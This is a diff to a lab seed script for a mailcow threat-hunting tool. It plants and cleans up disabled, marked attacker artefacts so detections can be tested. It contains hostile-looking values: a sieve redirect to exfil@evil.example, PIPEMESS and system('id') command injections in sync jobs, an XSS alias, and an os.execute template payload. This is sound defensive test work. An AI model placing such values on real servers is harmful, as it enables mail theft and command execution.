@@ -1,9 +1,10 @@
 #!/usr/bin/env bash
 # Plants (or removes) inert attacker artefacts in a DISPOSABLE mailcow lab so the hunt can be tested end to end.
 # Every artefact carries the marker "mcth-seed" and is disabled: sync jobs, API keys, aliases and BCC maps are
-# inactive, the event is DISABLEd, the hook is not executable, the webshell and script bodies never run, the UDF
-# names a library that does not exist and every address is a reserved documentation address. Values this script
-# overwrites (Redis UI and quarantine keys, custom-theme.js, the dovecot auth script) are restored by `clean`.
+# inactive, the footer belongs to a domain without an active mailbox, the event is DISABLEd, the hook is not
+# executable, the webshell and script bodies never run, the UDF names a library that does not exist and every
+# address is a reserved documentation address. Values this script overwrites (Redis UI and quarantine keys,
+# custom-theme.js, the dovecot auth script) are restored by `clean`.
 #
 # Usage: sudo tests/lab/seed.sh plant|clean --mailcow-dir DIR --i-understand-this-is-a-lab
 set -euo pipefail
@@ -68,6 +69,7 @@ clean(){
        DELETE FROM forwarding_hosts WHERE source='$MARK';
        DELETE FROM sender_acl WHERE logged_in_as LIKE '$MARK@%';
        DELETE FROM filterconf WHERE object='$DOM';
+       DELETE FROM domain_wide_footer WHERE domain='$DOM';
        DELETE FROM mysql.func WHERE name='mcth_seed_exec';
        DELETE FROM domain WHERE domain='$DOM' AND description='$MARK';" --force || true
   rm -f -- "$HOOK" "$SHELLPHP" "$SOCKV/$MARK.bin" "$NGXC" "$PHPINI"
@@ -83,15 +85,26 @@ clean(){
   echo "cleaned"
 }
 
-plant(){
-  sql "INSERT IGNORE INTO domain (domain, description, active) VALUES ('$DOM', '$MARK', 1);
-       INSERT IGNORE INTO mailbox (username, password, local_part, domain, attributes, active)
-         VALUES ('$MARK@$DOM', '{BLF-CRYPT}x', '$MARK', '$DOM', '{\"recovery_email\":\"recover@evil.example\"}', 0);
-       INSERT INTO imapsync_source (name, host1, port1, oauth_token_endpoint, active)
+# 2026-11 moved the source host to imapsync_source and custom_params to JSON; older releases keep both in imapsync
+plant_syncjob_sql(){
+  if [ -n "$(sql "SHOW TABLES LIKE 'imapsync_source';" -N)" ]; then
+    printf '%s' "INSERT INTO imapsync_source (name, host1, port1, oauth_token_endpoint, active)
          VALUES ('$MARK source', 'imap.evil.example', 993, 'http://127.0.0.1:8080/token', 0);
        INSERT INTO imapsync (user2, source_id, user1, custom_params, custom_params_legacy, regextrans2, active)
          VALUES ('$MARK@$DOM', LAST_INSERT_ID(), 'victim', '[{\"o\":\"pipemess\",\"v\":\"sh -c id\"}]',
-                 '--PIPEMESS id --skipsize', 's/a/b/;system(\"id\")', 0);
+                 '--PIPEMESS id --skipsize', 's/a/b/;system(\"id\")', 0);"
+  else
+    printf '%s' "INSERT INTO imapsync (user2, host1, port1, user1, password1, custom_params, regextrans2, active)
+         VALUES ('$MARK@$DOM', 'imap.evil.example', 993, 'victim', 'x', '--PIPEMESS id --skipsize', 's/a/b/;system(\"id\")', 0);"
+  fi
+}
+
+plant(){
+  local syncjob; syncjob="$(plant_syncjob_sql)"
+  sql "INSERT IGNORE INTO domain (domain, description, active) VALUES ('$DOM', '$MARK', 1);
+       INSERT IGNORE INTO mailbox (username, password, local_part, domain, attributes, active)
+         VALUES ('$MARK@$DOM', '{BLF-CRYPT}x', '$MARK', '$DOM', '{\"recovery_email\":\"recover@evil.example\"}', 0);
+       $syncjob
        INSERT INTO sieve_filters (username, script_desc, script_name, script_data, filter_type)
          VALUES ('$MARK@$DOM', '$MARK', 'active', 'require [\"copy\"];\nredirect :copy \"exfil@evil.example\";', 'postfilter');
        INSERT INTO alias (address, goto, domain, active) VALUES ('$MARK-<svg onload=alert(1)>@$DOM', 'exfil@evil.example', '$DOM', 0);
@@ -107,6 +120,8 @@ plant(){
        INSERT INTO forwarding_hosts (host, source, filter_spam) VALUES ('203.0.113.66', '$MARK', 0);
        INSERT INTO sender_acl (logged_in_as, send_as, external) VALUES ('$MARK@$DOM', '*', 0);
        INSERT INTO filterconf (object, \`option\`, value) VALUES ('$DOM', 'whitelist_from', '*@*');
+       INSERT INTO domain_wide_footer (domain, html, plain)
+         VALUES ('$DOM', '<p>$MARK</p>{% macro p(a=os.execute(\"true\")) %}{% endmacro %}', '{% if phone %}Tel. {= phone =}{% endif %}');
        INSERT INTO mysql.func (name, ret, dl, type) VALUES ('mcth_seed_exec', 0, 'mcth_seed_missing.so', 'function');
        CREATE TRIGGER mcth_seed_logs AFTER INSERT ON logs FOR EACH ROW SET @mcth_seed = NEW.id;
        CREATE EVENT mcth_seed_event ON SCHEDULE EVERY 1 DAY DISABLE DO DO 0;"
